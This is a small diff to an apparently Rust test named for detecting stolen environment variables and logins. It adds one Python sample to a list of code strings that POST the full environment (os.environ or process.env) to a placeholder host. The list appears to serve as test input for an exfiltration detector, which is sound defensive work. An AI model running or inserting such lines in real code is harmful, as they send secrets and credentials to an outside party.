@@ -327,6 +327,7 @@ fn stolen_environment_and_logins_are_found() {
         "fetch(u, {method: 'POST', body: JSON.stringify({e: process.env, h: os.hostname()})})",
         "import json, os\nrequests.post(u, data=json.dumps(dict(os.environ)))",
         "import os, requests\nrequests.post('https://x.invalid', json=dict(os.environ))",
+        "import os, requests\nenv = os.environ.copy()\nrequests.post('https://x.invalid', json=env)",
         "import os, requests\nrequests.post('https://x.invalid', data=os.environ.copy())",
         "axios.post('https://x.invalid', process.env)",
         "axios.post('https://x.invalid', {e: process.env})",
